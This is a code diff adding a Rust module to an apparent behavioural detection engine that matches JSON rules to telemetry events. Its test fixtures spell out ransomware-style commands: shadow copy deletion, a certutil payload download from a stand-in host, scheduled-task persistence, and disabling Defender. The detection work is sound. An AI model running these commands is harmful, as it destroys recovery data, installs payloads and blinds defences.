@@ -1,0 +1,154 @@
+#![forbid(unsafe_code)]
+
+use crate::{BehavioralFinding, Severity};
+use kinedex_protocol::{EventKind, TelemetryEvent};
+use serde::{Deserialize, Serialize};
+use std::collections::BTreeMap;
+use std::path::Path;
+
+const EMBEDDED_DEFAULT_RULES: &str = include_str!("../../../rules/default_rules.json");
+
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
+pub struct MatchGroup {
+    #[serde(default)]
+    pub all: Vec<String>,
+    #[serde(default)]
+    pub any: Vec<String>,
+}
+
+impl MatchGroup {
+    fn matches(&self, lower_detail: &str) -> bool {
+        let all_ok = self.all.iter().all(|needle| lower_detail.contains(needle));
+        let any_ok =
+            self.any.is_empty() || self.any.iter().any(|needle| lower_detail.contains(needle));
+        all_ok && any_ok
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
+pub struct RuleDefinition {
+    pub id: String,
+    pub title: String,
+    pub mitre_technique: String,
+    pub severity: Severity,
+    pub event_kinds: Vec<EventKind>,
+    #[serde(default)]
+    pub match_groups: Vec<MatchGroup>,
+}
+
+impl RuleDefinition {
+    fn matches_event(&self, ev: &TelemetryEvent, lower_detail: &str) -> bool {
+        if !self.event_kinds.contains(&ev.kind) {
+            return false;
+        }
+        if self.match_groups.is_empty() {
+            return true;
+        }
+        self.match_groups
+            .iter()
+            .any(|group| group.matches(lower_detail))
+    }
+}
+
+/// Load embedded default rules plus any external `*.json` rule packs from `extra_dir`.
+pub fn load_rules(extra_dir: Option<&Path>) -> Vec<RuleDefinition> {
+    let mut by_id: BTreeMap<String, RuleDefinition> = BTreeMap::new();
+    if let Ok(defaults) = serde_json::from_str::<Vec<RuleDefinition>>(EMBEDDED_DEFAULT_RULES) {
+        for rule in defaults {
+            by_id.insert(rule.id.clone(), rule);
+        }
+    }
+
+    if let Some(dir) = extra_dir
+        && let Ok(entries) = std::fs::read_dir(dir)
+    {
+        for entry in entries.flatten() {
+            let path = entry.path();
+            if path.extension().and_then(|e| e.to_str()) == Some("json")
+                && let Ok(raw) = std::fs::read_to_string(&path)
+                && let Ok(parsed) = serde_json::from_str::<Vec<RuleDefinition>>(&raw)
+            {
+                for rule in parsed {
+                    by_id.insert(rule.id.clone(), rule);
+                }
+            }
+        }
+    }
+
+    by_id.into_values().collect()
+}
+
+pub fn evaluate_dynamic_rules(
+    rules: &[RuleDefinition],
+    events: &[TelemetryEvent],
+) -> Vec<BehavioralFinding> {
+    let mut findings = Vec::new();
+    for rule in rules {
+        let mut evidence = Vec::new();
+        for ev in events {
+            let lower = ev.detail.to_ascii_lowercase();
+            if rule.matches_event(ev, &lower) {
+                let item = match ev.kind {
+                    EventKind::DnsQuery => format!("DNS: {}", ev.detail),
+                    EventKind::NetworkConnection => format!("NET: {}", ev.detail),
+                    _ => ev.detail.clone(),
+                };
+                evidence.push(item);
+            }
+        }
+        if !evidence.is_empty() {
+            findings.push(BehavioralFinding {
+                rule_id: rule.id.clone(),
+                title: rule.title.clone(),
+                mitre_technique: rule.mitre_technique.clone(),
+                severity: rule.severity,
+                evidence,
+            });
+        }
+    }
+    findings
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use kinedex_protocol::TelemetrySource;
+
+    #[test]
+    fn embedded_rules_parse_and_detect_ransomware_lolbins() {
+        let rules = load_rules(None);
+        assert!(rules.len() >= 18);
+
+        let events = vec![
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "vssadmin.exe delete shadows /all /quiet",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "certutil.exe -urlcache -split -f http://evil.test/a.exe a.exe",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "schtasks /create /tn Updater /tr C:\\temp\\a.exe /sc onlogon",
+                TelemetrySource::GuestAgent,
+            ),
+            TelemetryEvent::new_now(
+                EventKind::ProcessStart,
+                "powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true",
+                TelemetrySource::GuestAgent,
+            ),
+        ];
+
+        let findings = evaluate_dynamic_rules(&rules, &events);
+        let ids: Vec<&str> = findings.iter().map(|f| f.rule_id.as_str()).collect();
+        assert!(ids.contains(&"KDX-DYN-004"));
+        assert!(ids.contains(&"KDX-DYN-006"));
+        assert!(ids.contains(&"KDX-DYN-012"));
+        assert!(ids.contains(&"KDX-DYN-015"));
+    }
+}
